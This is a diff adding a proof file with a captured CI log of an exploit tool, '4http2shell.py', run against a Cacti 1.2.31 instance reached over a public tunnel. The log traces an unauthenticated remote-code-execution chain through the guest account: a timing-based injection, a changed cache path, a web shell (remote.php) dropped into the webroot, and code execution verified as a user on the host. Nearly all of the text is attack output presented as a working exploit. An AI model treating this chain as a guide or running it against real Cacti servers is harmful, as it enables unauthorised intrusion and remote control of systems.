@@ -1,0 +1,26 @@
+# proof: exploit run from GitHub Actions (Azure centralus) against a public HTTPS endpoint
+# target: stock Cacti 1.2.31, PHP 8.4, MariaDB 11.4, guest account enabled
+# reached over the internet through a cloudflared tunnel, no VPN, no allow-list
+# workflow run: https://github.com/thiscitze/cacti-4http2shell/actions/runs/46014244789
+
+^[[36;1m  timeout 120 python -X utf8 4http2shell.py -u "$t" $EXTRA 2>&1 | tail -n 60^[[0m
+^[[36;1m  echo "---- exit ${PIPESTATUS[0]}"^[[0m
+unauthenticated rce  ┬À  cacti 1.x  ┬À  guest account               
+Ôöé   target   https://red-discussions-skirt-enclosed.trycloudflare.com          Ôöé
+Ôöé  webroot   C:/Users/thero/AppData/Local/Temp/cactilab/cacti-release-1.2.31   Ôöé
+Ôöé    shell   remote.php                                                        Ôöé
+Ô£ô preflight: guest session, csrf, preview
+baseline     441 ms  
+injected    4420 ms  
+realtime_cache_path -> C:/Windows/Temp
+Ô£ô environment: realtime cache, host alignment
+webroot                           preview    realtime     fetch   result  
+Ô£ô upload: write shell, verify over http
+Ôöé  SHELL DROPPED                                                               Ôöé
+Ôöé    target    https://red-discussions-skirt-enclosed.trycloudflare.com        Ôöé
+Ôöé     shell    https://red-discussions-skirt-enclosed.trycloudflare.com/rem    Ôöé
+Ôöé    verify    desktop-ziu4hva\thero                                           Ôöé
+Ôöé  curl                                                                        Ôöé
+Ôöé  revert: UPDATE poller_item SET action=<original>, arg1=<original> WHERE     Ôöé
+---- exit 0
+
